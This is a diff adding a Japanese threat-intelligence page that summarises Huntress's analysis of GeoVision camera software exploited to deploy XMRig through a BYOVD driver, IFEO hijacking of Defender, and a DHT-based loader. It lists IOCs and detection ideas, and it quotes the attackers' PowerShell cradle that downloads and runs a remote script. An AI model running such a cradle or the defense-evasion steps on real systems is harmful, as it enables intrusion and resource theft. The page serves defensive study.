@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>GeoVision カメラソフトの悪用 — BYOVD と IFEO ハイジャックを経て XMRig へ | TTP Watch</title>
+<style>
+  body { font-family: "Optimistic AI VF", system-ui, sans-serif; margin: 0; background: #fff; color: #1c1e21; line-height: 1.7; }
+  .wrap { max-width: 880px; margin: 0 auto; padding: 24px 20px 64px; }
+  .site { font-size: 13px; color: #606770; border-bottom: 2px solid #1c1e21; padding-bottom: 8px; }
+  .site b { color: #1c1e21; }
+  h1 { font-size: 24px; line-height: 1.4; margin: 20px 0 8px; }
+  .meta { font-size: 13px; color: #606770; border-bottom: 1px solid #ddd; padding-bottom: 12px; }
+  nav { font-size: 13.5px; margin: 12px 0 24px; }
+  nav a { margin-right: 16px; }
+  .tag { display: inline-block; font-size: 12px; border: 1px solid #999; border-radius: 999px; padding: 1px 9px; margin: 2px 3px 2px 0; color: #333; }
+  .tag.status { border-color: #2e7d32; color: #2e7d32; background: #eef7ee; }
+  .tag.tactic { border-color: #5b7fa6; color: #2f4d6d; }
+  h2 { font-size: 17px; margin: 28px 0 8px; border-bottom: 1px solid #ddd; padding-bottom: 4px; }
+  .chain { border: 1px solid #ddd; padding: 12px 16px; font-size: 14px; background: #fafafa; }
+  .chain .arrow { color: #888; padding: 0 4px; }
+  table { border-collapse: collapse; width: 100%; font-size: 14px; }
+  th, td { border-bottom: 1px solid #e3e3e3; text-align: left; padding: 6px 8px; vertical-align: top; }
+  th { width: 180px; color: #606770; font-weight: 600; }
+  code { font-family: ui-monospace, monospace; font-size: 12.5px; background: #f2f2f2; padding: 0 4px; border-radius: 3px; word-break: break-all; }
+  .note { font-size: 13px; color: #606770; }
+  ul { margin: 6px 0; padding-left: 20px; }
+  li { margin: 4px 0; font-size: 14.5px; }
+  a { color: #1a5fb4; }
+  .footer { margin-top: 40px; border-top: 1px solid #ddd; font-size: 12.5px; color: #888; padding-top: 10px; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="site"><b>Jawfish Lab.</b> / TTP Watch</div>
+  <nav>
+    <a href="index.html">一覧</a>
+    <a href="matrix.html">ATT&amp;CK マトリックス</a>
+    <a href="reports.html">統合レポート</a>
+    <a href="about.html">方法について</a>
+  </nav>
+
+  <h1>GeoVision カメラソフトの悪用 — BYOVD と IFEO ハイジャックを経て XMRig へ</h1>
+  <div class="meta">
+    報告: 2026-11-13　取り込み: 2026-12-05<br>
+    <span class="tag status">分析済み（単一ソース）</span>
+    <span class="tag">Huntress</span>
+    <span class="tag">GeoVision</span>
+    <span class="tag">XMRig</span>
+  </div>
+
+  <h2>手順の流れ</h2>
+  <div class="chain">
+    公開露出の GeoVision サービス GeoStartupAgentService.exe <span class="arrow">→</span> PowerShell ダウンロードクレードル <span class="arrow">→</span> スクリプト a／b／c の展開 <span class="arrow">→</span> wsftprm.sys（BYOVD）と IFEO ハイジャック <span class="arrow">→</span> Go 製ローダ update.exe（DHT＋PKARR で C2 解決） <span class="arrow">→</span> スケジュールタスクで永続化 <span class="arrow">→</span> XMRig（ApplyUpdate.exe）
+  </div>
+
+  <h2>要約</h2>
+  <p>公開露出していた GeoVision（台湾の監視カメラ／入退室管理ベンダー）のカメラ管理ソフトが悪用され、そのサービス GeoStartupAgentService.exe からコマンドシェルと PowerShell のダウンロードクレードルが起動し、段階的にスクリプトが展開された。Defender のチェックと書込可能フォルダの探索、脆弱なドライバ wsftprm.sys（kvckiller.sys）の持ち込み（BYOVD）、Defender 関連3実行ファイルへの IFEO Debugger ハイジャックを経て、BitTorrent DHT と PKARR で C2 の所在を引く Go 製ローダ update.exe がスケジュールタスクで永続化し、最終的に XMRig（ApplyUpdate.exe）が配置された。Huntress SOC の観測では 13 組織にまたがる広範な活動で、大半は 2026年11月8〜10日に集中した。</p>
+
+  <h2>観測・推論・仮説</h2>
+  <table>
+    <tr><th>観測（一次情報）</th><td>
+      <ul>
+        <li>活動の起点は全件 GeoStartupAgentService.exe で、多くの端末で NT AUTHORITY\SYSTEM として実行された。対象端末の外部 IP は Shodan 上で公開露出していた GeoVision デバイス／管理インターフェースに結びついた（Huntress）</li>
+        <li>最初のコマンドは <code>cmd.exe /c powershell -c iex (new-object net.webclient).downloadstring('hxxp://45[.]32[.]117[.]34/a')</code>。ここからスクリプト a（メモリ内実行。書込可能ディレクトリ探索と Defender の有効性確認）、b（ディスクに書かれ WMI で起動。同じ探索ののち kvckiller.sys をダウンロード）、c（メモリ内実行。update.exe をダウンロードして実行）が展開された</li>
+        <li>kvckiller.sys の実体はカーネルモードドライバ wsftprm.sys で、BYOVD で Defender 等の保護を妨害するために過去に悪用されてきたもの（VirusTotal の同定による、と Huntress）</li>
+        <li>IFEO Debugger の設定が3件書かれた。対象は MsMpEng.exe、SecurityHealthService.exe、SecurityHealthSystray.exe で、起動が systray.exe へリダイレクトされる</li>
+        <li>update.exe は Go 製のカスタムローダで 156.246.94[.]183 へ接続。当時この IP に結びついていたドメイン cctv-update[.]top は 11月7日 02:40 UTC に登録された。BitTorrent Mainline DHT クライアントと PKARR リゾルバを内蔵し、公開鍵からサーバーの現アドレスを DHT 上で引けるため、新たなドメイン登録なしにインフラを移転できる</li>
+        <li>永続化はスケジュールタスク PackageUpdater（update.exe を15分ごとに再実行）と、一部端末での PackageUpdater_Startup（システム起動時、SYSTEM 権限）</li>
+        <li>最終ペイロードは XMRig（ApplyUpdate.exe）</li>
+        <li>WebCamServer.exe が 2.59.133[.]151 へ接続していた。Huntress はこれを "Likely source of exploitation" と位置づける</li>
+        <li>静的解析に基づく追加の検知機会として Huntress が挙げたもの: システムの DNS クライアント以外のプロセスによる 8.8.8[.]8／8.8.4[.]4／1.1.1[.]1 への DNS クエリ、GeoVision サーバー／WebCamServer.exe からの UDP 6881 番等の DHT トラフィック、update.exe が起動する schtasks /Create</li>
+      </ul>
+    </td></tr>
+    <tr><th>推論</th><td>
+      <ul>
+        <li>初期侵入は公開露出した GeoVision ソフトの悪用（Huntress は ATT&amp;CK 表で T1190 とする）が、悪用された具体的な脆弱性や機構は本アドバイザリに書かれていない。CVE の言及もない</li>
+        <li>目的は計算資源の横取り（クリプトマイニング）で、情報窃取や横移動の観測は報告されていない。金銭目的のばらまき型とみるのが自然</li>
+        <li>cctv-update[.]top の登録（11/7）と活動の山（11/8〜10）は近接しており、キャンペーン用に用意されたインフラの可能性が高い</li>
+      </ul>
+    </td></tr>
+    <tr><th>仮説（未確認）</th><td>
+      <ul>
+        <li>悪用の具体機構（既知脆弱性か、認証不備か、サービスのコマンド実行機能の悪用か）は未確認</li>
+        <li>カメラ管理ソフトを入口にする手口は Huntress 自身が「過去にも複数件見た」と述べており、GeoVision 固有というより、公開露出したカメラ／監視系ソフト全般を狙う継続的なパターンの一例である可能性</li>
+      </ul>
+    </td></tr>
+  </table>
+
+  <h2>ATT&amp;CK タグ（後付け・暫定）</h2>
+  <p class="note">一次情報に Huntress 自身の ATT&amp;CK 対応表があるため、それを土台に T1047（WMI 起動）を追加した。</p>
+  <p>
+    <span class="tag tactic">Resource Development</span><span class="tag tactic">Initial Access</span><span class="tag tactic">Execution</span><span class="tag tactic">Persistence</span><span class="tag tactic">Defense Evasion</span><span class="tag tactic">Discovery</span><span class="tag tactic">Command and Control</span><span class="tag tactic">Impact</span>
+  </p>
+  <ul>
+    <li>T1608.001 Stage Capabilities: Upload Malware（スクリプト a／b／c を 45.32.117[.]34 に置き、侵害端末がそこから取得して実行した）</li>
+    <li>T1190 Exploit Public-Facing Application（公開露出していた GeoVision ソフトウェアの悪用）</li>
+    <li>T1059.003 Windows Command Shell（GeoStartupAgentService.exe が cmd.exe を起動）</li>
+    <li>T1059.001 PowerShell（ダウンロードクレードルと各スクリプト）</li>
+    <li>T1047 Windows Management Instrumentation（b.ps1 を WMI で起動。Huntress の表にはなく本文記述から追加）</li>
+    <li>T1053.005 Scheduled Task（PackageUpdater と PackageUpdater_Startup）</li>
+    <li>T1112 Modify Registry（IFEO Debugger 設定の書込）</li>
+    <li>T1685 Disable or Modify Tools（Defender の無効化試行と IFEO によるセキュリティコンポーネントの起動妨害。現行 ATT&amp;CK では T1685 が有効な ID で、旧来の T1562.001 は revoked）</li>
+    <li>T1083 File and Directory Discovery（書込可能ディレクトリの探索）</li>
+    <li>T1518.001 Software Discovery: Security Software Discovery（Defender の有効性確認）</li>
+    <li>T1105 Ingress Tool Transfer（kvckiller.sys、update.exe、XMRig のダウンロード）</li>
+    <li>T1568 Dynamic Resolution（DHT と PKARR による C2 所在の動的解決）</li>
+    <li>T1496.001 Resource Hijacking: Compute Hijacking（XMRig による計算資源の横取り）</li>
+    <li>自由分類: BYOVD と IFEO Debugger ハイジャック — 脆弱なカーネルドライバを持ち込んで保護を妨害し、Defender 関連3実行ファイルの起動を systray.exe へリダイレクトする</li>
+  </ul>
+
+  <h2>検知</h2>
+  <table>
+    <tr><th>ソース記載</th><td>
+      <ul>
+        <li>GeoStartupAgentService.exe から起動する想定外のコマンドシェルや PowerShell を探す（Huntress の緩和ガイダンス）</li>
+        <li>静的解析由来の機会（Huntress）: システム DNS クライアント以外のプロセスによる 8.8.8[.]8／8.8.4[.]4／1.1.1[.]1 への DNS クエリ、GeoVision サーバー／WebCamServer.exe からの外向き UDP DHT トラフィック（6881番等）、update.exe が起動する schtasks /Create</li>
+        <li>IOC 照合: a／b／c スクリプトの SHA-256 b673c4d7…（一次情報の IOC 表では3スクリプトに対して単一の値だけが掲げられており、スクリプトごとの内訳は不明）、wsftprm.sys の SHA-256 ff5dbdcf…、update.exe の SHA-256 f1235751…、IP 45.32.117[.]34／156.246.94[.]183／2.59.133[.]151、ドメイン cctv-update[.]top、タスク名 PackageUpdater／PackageUpdater_Startup</li>
+      </ul>
+    </td></tr>
+    <tr><th>導いた観点（推論）</th><td>
+      <ul>
+        <li>IFEO Debugger 値の棚卸しは汎用に効く。MsMpEng.exe 等のセキュリティ製品キーに Debugger が設定されていないかをレジストリで定期確認する観点は、このキャンペーン以外にも使える（推論）</li>
+        <li>監視カメラ管理ソフトのような「業務系だが情シス管理外になりがちなソフト」の公開露出を、攻撃面の棚卸し対象に含める観点。GeoVision に限らず、サービスプロセスからシェルが生える挙動は汎用の検知軸になる（推論）</li>
+      </ul>
+    </td></tr>
+  </table>
+
+  <h2>裏付け</h2>
+  <p>X 投稿（Virus Bulletin）は Huntress アドバイザリへの紹介で、独立した裏付けではない。他ベンダー・メディアの独立報告は未確認。同じ Huntress の一次情報として Device Code Phishing と ClickFix の進化があるが、キャンペーン上の関連はない。</p>
+  <p>一次情報側の表記不整合: 冒頭は「ten accounts and 13 organizations」、ATT&amp;CK 表の T1190 の項では「nine accounts and 13 organizations」とあり、アカウント数が食い違う。組織数13は一致。本記録では冒頭の「10アカウント／13組織」を主に引いた。</p>
+
+  <h2>出典</h2>
+  <ul>
+    <li>一次情報: Huntress, Austin Worline / Peter Moote / Anthony Gibbs「Threat Advisory: GeoVision Camera Software Exploited to Drop XMRig」（2026-11-13）— <a href="https://www.huntress.com/blog/geovision-camera-software-xmrig-cryptominer">huntress.com</a></li>
+    <li>告知ポスト: @virusbtn（2026-12-04）: <a href="https://x.com/virusbtn/status/2128786087006879868">x.com/virusbtn/status/2128786087006879868</a></li>
+  </ul>
+  <p class="note">確度について: Huntress の Threat Advisory を精読した単一ソースの記録です。悪用の具体機構はアドバイザリに書かれておらず、CVE の言及もありません。アカウント数には一次情報側の表記不整合（冒頭10件／ATT&amp;CK 表9件）があります。</p>
+
+  <div class="footer">TTP Watch — Jawfish Lab.<br>
+  このサイトのレコードは AI（LLM）を使って生成・レビューし、人間が承認したものです。内容の正確性は保証しませんので、必ず一次情報で確認してください。詳しくは<a href="about.html">方法について</a>をご覧ください。</div>
+</div>
+<!-- Cloudflare Web Analytics --><script type='module' src='https://static.cloudflareinsights.com/beacon.min.js' data-cf-beacon='{"token": "a9208190812d4511813a12aa4ed51229"}'></script><!-- End Cloudflare Web Analytics -->
+</body>
+</html>
